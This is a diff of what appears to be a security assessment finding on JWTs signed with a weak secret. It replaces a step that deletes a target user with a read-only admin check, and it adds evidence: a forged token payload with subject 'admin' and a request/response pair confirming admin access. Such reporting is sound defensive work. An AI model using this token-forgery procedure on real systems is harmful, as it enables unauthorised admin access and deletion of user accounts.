@@ -232,11 +232,11 @@ The application signs JWTs with a weak, guessable secret. An attacker who obtain
 
 5. Send an administrative request with the forged token:
  
-   DELETE /users/v1/<target_user> HTTP/1.1
-   
-   Authorization: Bearer <FORGED_TOKEN>
+   GET /me HTTP/1.1
 
-6. Verify success: the API returns 200 OK and the target user is deleted, confirming admin-level access.
+   Authorization: Bearer [REDACTED]
+
+6. Verify success: the API returns 200 OK and the "admin": field equals true, confirming admin-level access.
 
 **Evidence**
 
@@ -260,5 +260,34 @@ HTTP/1.1 200 OK
 {
       "auth_token":"[REDACTED]",
       "message":"Successfully logged in.",
+      "status":"success"
+}
+
+#### 2. Payload after manipulation
+
+{
+      "exp": 1895450935,
+      "iat": 1795450875,
+      "sub": "admin"
+}
+
+#### 3. Proof that the forged token grants admin access
+
+Request:
+
+GET /me HTTP/1.1
+
+Authorization: Bearer [REDACTED]
+
+Response:
+
+HTTP/1.1 200 OK
+
+{
+      "data":{
+            "admin":true,
+            "email":"admin@mail.com",
+            "username":"admin"
+      },
       "status":"success"
 }
